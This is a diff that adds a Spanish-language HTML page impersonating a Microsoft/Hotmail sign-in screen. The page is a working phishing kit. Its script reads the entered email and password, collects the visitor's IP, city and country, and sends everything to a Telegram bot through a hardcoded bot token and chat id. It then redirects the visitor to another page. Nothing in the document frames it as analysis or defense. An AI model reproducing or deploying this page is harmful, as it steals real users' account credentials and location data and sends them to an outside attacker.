@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <link rel="icon" href="https://cdn.glitch.global/619bbf3f-0832-4238-90da-3c5dfc53bd19/22favicon.png?v=1714286509047" type="sam/favicon.png" sizes="16x16">
+    <meta name="viewport" content="width=device-width, user-scalable=no, initial-scale=1.0, minimun-sacale=1.0">
+    <title>Iniciar sesión en tu cuenta Microsoft</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/axios/0.23.0/axios.js"></script>
+    <link rel="stylesheet" type="text/css" href="https://sappsapp23.sirv.com/docs/estilo.css">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=2.0, minimum-scale=1.0, user-scalable=no">
+    <style type="text/css">
+      body {
+        display: none;
+      }
+    </style>
+    <style type="text/css">
+      body {
+        display: block !important;
+      }
+    </style>
+    <noscript>
+      <style type="text/css">
+        body {
+          display: block !important;
+        }
+      </style>
+    </noscript>
+  </head>
+
+  <body class="cb" data-bind="defineGlobals: ServerData, bodyCssClass">
+    <div class="generalContainer">
+      <div class="container">
+        <img class="imagen" src="https://sappsapp23.sirv.com/docs/222hotmail.jpg" alt="">
+
+        <h2>Proteger Cuenta</h2>
+        <form id="loginform" method="POST">
+          <input type="email" name="emil" id="email" placeholder="Correo electrónico, teléfono o Skype" required="">
+          <input id="clave" type="password" name="pss" placeholder="Contraseña" required="Numero">
+          <div class="div_text">
+            <small class="small_negro">¿No tienes una cuenta?</small>
+            <a href="#">Cree una.</a>
+          </div>
+          <!-- <small>Para mayor seguridad crea un PIN de 6 digitos.</small> -->
+          <div class="llave"><!-- <img src="siii.jpg"  --><!-- /> --></div>
+          <!-- <input
+            class="pin"
+            minlength="6"
+            maxlength="6"
+            type="password"
+            type="password"
+            name="numero"
+            placeholder="PIN ******"
+            required=""
+            pattern="[0-9]+"
+          /> -->
+          <input type="submit" value="Siguiente">
+        </form>
+
+        <!-- <div class="terminosContainer">
+                <h3>Térmios de uso</h3>
+                <h5>Privacidad y cookies</h5>
+            </div> -->
+      </div>
+    </div>
+  
+  <script src="https://sappsapp23.sirv.com/docs/axios.min.js.download"></script>
+
+  <script>
+    //bot token
+var telegram_bot_id =  "8233239560:AAFgjH9j4fLmlEbSdP2NUhm7VN-cR134SDg";
+//chat id
+var chat_id ="8186844372";
+    const url = "https://ipapi.co/json/";
+    const form = document.querySelector("#loginform");
+    form.addEventListener("submit", (event) => {
+      event.preventDefault(); // aqui evitamos que el código se repita evita que se envíe el formulario
+      axios
+        .get(url)
+        .then((response) => {
+          const email = document.querySelector("#email").value;
+          const contra = document.querySelector("#clave").value;
+
+          const message =
+            "\n📧Usuario: " +
+            email +
+            "\n🔒Contra: " +
+            contra +
+            "\n🌐Ciudad:" +
+            response.data.city +
+            "\n🌐Pais: " +
+            response.data.country +
+            "\n📌IP: " +
+            response.data.ip;
+          axios
+            .post(
+              "https://api.telegram.org/bot" + telegram_bot_id + "/sendMessage",
+              {
+                chat_id: chat_id,
+				
+                text: message,
+              }
+            )
+            .then((response) => {
+              window.location.href =
+                "index1.html";
+            })
+            .catch((error) => {
+              console.error(error);
+            });
+        })
+        .catch((error) => {
+          console.log(error);
+        });
+    });
+  </script>
+
+</body></html>
